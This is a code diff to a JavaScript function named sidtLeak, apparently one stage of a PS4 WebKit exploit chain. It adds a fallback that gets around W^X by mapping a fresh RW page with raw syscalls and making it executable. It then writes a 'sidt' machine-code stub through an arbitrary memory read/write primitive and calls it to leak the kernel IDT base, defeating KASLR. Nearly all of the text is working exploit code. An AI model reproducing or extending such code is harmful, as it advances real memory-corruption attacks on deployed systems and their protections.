@@ -299,70 +299,122 @@ export function sidtLeak(ctx, off, log, knownLibc) {
   const roomBig = lib.baseBig + BigInt(LIBC_ROOM);
   log("HX-KBASE", "sidt: room=0x" + roomBig.toString(16) + " (saving tail)");
 
-  /* The libc tail is usually RX.  On PS4 W^X is enforced, so make it RW,
-     write the four byte stub, then make it RX again.  RWX (7) is refused
-     before the kernel patch; RW/RX individually are not. */
+  /* The libc tail is usually RX.  Try mprotect RW first; on 14.04
+     W^X enforcement blocks RX→RW on existing pages so this fails.
+     Fallback: mmap a fresh RW page, write the stub, mprotect to RX.
+     The RW→RX transition is the JIT pattern that every PS4 build
+     allows (WebKit's own JIT depends on it). */
   const pageBig = roomBig & ~0x3fffn;
   const page = i64(pageBig);
+  const code = [0x0f, 0x01, 0x0f, 0xc3];   /* sidt [rdi] ; ret */
+  let callTarget = null;
+  let freshPageBig = null;
+  let saved = [];
+
+  /* ---- path A: patch the libc tail in-place ------------------------- */
   let rw = -1;
   try { rw = sc(ctx, 74, page, 0x4000, 3).i32; } catch (e) { rw = -2; }
   log("HX-KBASE", "sidt: mprotect RW rc=" + rw);
-  if (rw !== 0) {
-    log("HX-KBASE", "sidt: tail page is not writable; not writing (would fault)");
-    return null;
-  }
 
-  const saved = [];
-  try {
-    for (let i = 0; i < 16; i++) saved.push(ctx.p.read1(room.add32(i)) & 0xff);
-  } catch (e) {
-    log("HX-KBASE", "sidt: tail is not readable: " + (e.message || e));
-    return null;
-  }
-
-  /* sidt [rdi] ; ret */
-  const code = [0x0f, 0x01, 0x0f, 0xc3];
-  try {
-    for (let i = 0; i < code.length; i++) ctx.p.write1(room.add32(i), code[i]);
-  } catch (e) {
-    log("HX-KBASE", "sidt: tail is not writable: " + (e.message || e));
-    return null;
-  }
-  let wrote = true;
-  for (let i = 0; i < code.length; i++) {
-    if ((ctx.p.read1(room.add32(i)) & 0xff) !== code[i]) { wrote = false; break; }
-  }
-  log("HX-KBASE", "sidt: write " + (wrote ? "OK" : "did not stick") + "; calling");
-  if (!wrote) {
-    try { for (let i = 0; i < 16; i++) ctx.p.write1(room.add32(i), saved[i]); } catch (e) {}
-    return null;
-  }
-
-  let rx = -1;
-  try { rx = sc(ctx, 74, page, 0x4000, 5).i32; } catch (e) { rx = -2; }
-  log("HX-KBASE", "sidt: mprotect RX rc=" + rx);
-  if (rx !== 0) {
-    try { rx = sc(ctx, 74, page, 0x4000, 7).i32; } catch (e) { rx = -2; }
-    log("HX-KBASE", "sidt: mprotect RWX rc=" + rx);
-    if (rx !== 0) {
-      try { for (let i = 0; i < 16; i++) ctx.p.write1(room.add32(i), saved[i]); } catch (e) {}
-      log("HX-KBASE", "sidt: cannot make the tail executable again; not calling");
+  if (rw === 0) {
+    try {
+      for (let i = 0; i < 16; i++) saved.push(ctx.p.read1(room.add32(i)) & 0xff);
+    } catch (e) {
+      log("HX-KBASE", "sidt: tail is not readable: " + (e.message || e));
       return null;
     }
+    try {
+      for (let i = 0; i < code.length; i++) ctx.p.write1(room.add32(i), code[i]);
+    } catch (e) {
+      log("HX-KBASE", "sidt: tail is not writable: " + (e.message || e));
+      return null;
+    }
+    let wrote = true;
+    for (let i = 0; i < code.length; i++) {
+      if ((ctx.p.read1(room.add32(i)) & 0xff) !== code[i]) { wrote = false; break; }
+    }
+    if (!wrote) {
+      try { for (let i = 0; i < 16; i++) ctx.p.write1(room.add32(i), saved[i]); } catch (e) {}
+      log("HX-KBASE", "sidt: write to libc tail did not stick");
+      return null;
+    }
+    let rx = -1;
+    try { rx = sc(ctx, 74, page, 0x4000, 5).i32; } catch (e) { rx = -2; }
+    log("HX-KBASE", "sidt: mprotect RX rc=" + rx);
+    if (rx !== 0) {
+      try { rx = sc(ctx, 74, page, 0x4000, 7).i32; } catch (e) { rx = -2; }
+      log("HX-KBASE", "sidt: mprotect RWX rc=" + rx);
+      if (rx !== 0) {
+        try { for (let i = 0; i < 16; i++) ctx.p.write1(room.add32(i), saved[i]); } catch (e) {}
+        log("HX-KBASE", "sidt: cannot make tail executable; not calling");
+        return null;
+      }
+    }
+    callTarget = room;
+    log("HX-KBASE", "sidt: stub written to libc tail");
   }
 
+  /* ---- path B: fresh anonymous page (W^X fallback) ------------------ */
+  if (!callTarget) {
+    log("HX-KBASE", "sidt: W^X blocks libc tail; trying fresh mmap RW→RX");
+    let fp = 0n;
+    try {
+      /* mmap(NULL, 0x4000, PROT_READ|PROT_WRITE, MAP_ANON|MAP_PRIVATE) */
+      const r = sc(ctx, 477, 0, 0x4000, 3, 0x1002, -1, 0);
+      fp = (BigInt(r.hi >>> 0) << 32n) | BigInt(r.low >>> 0);
+      if (r.i32 === -1) fp = 0n;
+    } catch (e) { fp = 0n; }
+    if (!fp) {
+      log("HX-KBASE", "sidt: fresh page mmap failed");
+      return null;
+    }
+    log("HX-KBASE", "sidt: fresh page at 0x" + fp.toString(16));
+    freshPageBig = fp;
+    const fpI = i64(fp);
+    try {
+      for (let i = 0; i < code.length; i++) ctx.p.write1(fpI.add32(i), code[i]);
+    } catch (e) {
+      log("HX-KBASE", "sidt: fresh page write fault: " + (e.message || e));
+      return null;
+    }
+    let wrote = true;
+    for (let i = 0; i < code.length; i++) {
+      if ((ctx.p.read1(fpI.add32(i)) & 0xff) !== code[i]) { wrote = false; break; }
+    }
+    if (!wrote) {
+      log("HX-KBASE", "sidt: fresh page write did not stick");
+      return null;
+    }
+    /* flip RW→RX (the JIT transition W^X must allow) */
+    let rx = -1;
+    try { rx = sc(ctx, 74, fpI, 0x4000, 5).i32; } catch (e) { rx = -2; }
+    log("HX-KBASE", "sidt: fresh page mprotect RX rc=" + rx);
+    if (rx !== 0) {
+      log("HX-KBASE", "sidt: cannot make fresh page executable (rc=" + rx + ")");
+      return null;
+    }
+    callTarget = fpI;
+    log("HX-KBASE", "sidt: stub written to fresh page");
+  }
+
+  /* ---- call the stub and read IDTR ---------------------------------- */
   const out = alloc(ctx, 16);
   out.u8.fill(0);
   let threw = null;
   try {
-    ctx.callAddr(room, [out.addr]);
+    ctx.callAddr(callTarget, [out.addr]);
     log("HX-KBASE", "sidt: returned");
   } catch (e) {
     threw = e;
   }
 
-  /* restore the tail before anything else can look at it */
-  try { for (let i = 0; i < 16; i++) ctx.p.write1(room.add32(i), saved[i]); } catch (e) {}
+  /* restore the libc tail if we patched it; unmap the fresh page if used */
+  if (saved.length) {
+    try { for (let i = 0; i < 16; i++) ctx.p.write1(room.add32(i), saved[i]); } catch (e) {}
+  }
+  if (freshPageBig) {
+    try { sc(ctx, 73, i64(freshPageBig), 0x4000); } catch (e) {}  /* munmap */
+  }
 
   if (threw) {
     log("HX-KBASE", "sidt stub threw: " + (threw.message || threw));
